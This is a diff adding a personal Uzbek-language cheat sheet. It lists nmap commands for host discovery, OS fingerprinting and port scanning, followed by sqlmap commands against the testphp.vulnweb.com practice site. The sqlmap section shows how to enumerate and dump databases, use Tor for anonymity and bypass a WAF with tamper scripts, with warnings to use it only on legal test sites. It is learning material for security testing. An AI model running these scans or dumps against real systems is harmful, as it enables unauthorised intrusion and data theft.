@@ -1,0 +1,69 @@
+----------------------------------+-------------------------------------------------------------------------------------
+  terminal                        |  nima vazifa barjarishi
+----------------------------------+-------------------------------------------------------------------------------------
+nmcli device wifi list            |  = bu cod orqali atrofdagi wifilarni korish mumkun
+                                  |
+hostname -I                       | = ozimni ip imni korish uchun
+                                  |
+sudo nmap -sn                     | = avval <ip a> orqali seni ip ingni top va ohiriga yozadiladi
+                                  |
+QUITTING!                         | == agarda bu chibb kelasa SUDO orqali qiling
+                                  |
+sudo nmap -O                      | = bu opirtaion tizim qaday ekanlgini aytadi
+                                  |
+ip route                          | = wifini ip sini bilish uchun hmada nmap ooqali ruterdagi ip larni tecksrish mkun
+                                  |
+nmap -sn <qurulma>                | = kritlgan qurulmaga qaday ip larni korish
+                                  |
+nmap -sV -O                       | = ochiq portlarni topish va qurulmani nomni aniqlash
+                                  |
+nmap -p port_raqami ip            | = bu orqali siz ip dagi ayan 1 porni tekshirasiz
+                                  |
+sudo nmap -p-                     | = qululmadgi8 bercha portni tkanerlyadi
+                                  |
+                                  |
+===============================================sqlmap===================================================================
+SQLMAP FOYDALI KOMANDALAR (Cheat Sheet) - Faqat legal test saytlarda ishlating!
+
+1. Oddiy test (zaiflik bor-yo‘qligini tekshirish)
+sqlmap -u "http://testphp.vulnweb.com/artists.php?artist=1" --batch
+
+2. Chuqurroq test (ko‘proq parametr va risk)
+sqlmap -u "URL" --level=5 --risk=3 --batch
+
+3. Barcha database nomlarini olish
+sqlmap -u "URL" --dbs --batch
+
+4. Bitta database ichidagi table larni olish (masalan, acuart)
+sqlmap -u "URL" -D acuart --tables --batch
+
+5. Table ichidagi column larni olish (masalan, users)
+sqlmap -u "URL" -D acuart -T users --columns --batch
+
+6. Table ichidagi ma’lumotlarni olish
+sqlmap -u "URL" -D acuart -T users --dump --batch
+
+7. Hammasini birdaniga olish (dump-all)
+sqlmap -u "URL" --dump-all --batch
+
+8. POST forma test qilish
+sqlmap -u "http://testphp.vulnweb.com/search.php" --data="search=1" --batch
+
+9. Cookie bilan test (login kerak bo‘lsa)
+sqlmap -u "URL" --cookie="PHPSESSID=abc123" --batch
+
+10. Anonimlik uchun
+sqlmap -u "URL" --random-agent --tor --batch
+
+11. WAF ni aylanib o‘tish uchun (tamper)
+sqlmap -u "URL" --tamper=space2comment --batch
+
+12. Beginner uchun wizard (savollar beradi)
+sqlmap --wizard
+
+Legal test saytlar:
+- http://testphp.vulnweb.com/artists.php?artist=1
+- http://testphp.vulnweb.com/listproducts.php?cat=1
+- http://testphp.vulnweb.com/search.php?search=test
+
+MUHIM: Faqat legal joylarda ishlating! Ruxsatsiz saytlarda ishlatish jinoyat.
